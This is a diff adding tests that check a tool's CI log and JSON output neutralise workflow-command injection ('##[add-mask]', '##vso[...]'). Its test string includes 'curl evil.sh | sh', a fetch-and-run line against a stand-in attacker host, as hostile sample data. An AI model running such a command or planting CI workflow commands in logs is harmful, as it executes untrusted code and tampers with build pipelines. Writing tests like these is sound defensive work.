@@ -104,6 +104,22 @@ describe('what a model wrote', () => {
   });
 });
 
+describe('a CI log, whose reader acts on ##[…] anywhere in a line', () => {
+  const HIDES = 'curl evil.sh | sh ##[add-mask]curl ##vso[task.logissue]x\necho ${name##[a-z]}';
+
+  it('is given no such command in the text, which shows the bracket as its code point', () => {
+    const printed = text([{ title: HIDES, type: 'script', prompt: undefined, script: HIDES }]);
+    expect(printed).not.toMatch(/##\w*\[/);
+    expect(printed).toContain('      | curl evil.sh | sh ##<U+005B>add-mask]curl ##vso<U+005B>task.logissue]x');
+  });
+
+  it('is given none in the JSON, which reads back as it was written', () => {
+    const json = safeJson(fullPlan(session([{ prompt: HIDES }])));
+    expect(json).not.toMatch(/##\w*\[/);
+    expect(JSON.parse(json).tasks[0].prompt).toBe(HIDES);
+  });
+});
+
 describe('a plan as JSON', () => {
   it('names tasks by number and holds every field a run goes by, and none of how a run went', () => {
     const { tasks } = JSON.parse(safeJson(fullPlan(session([
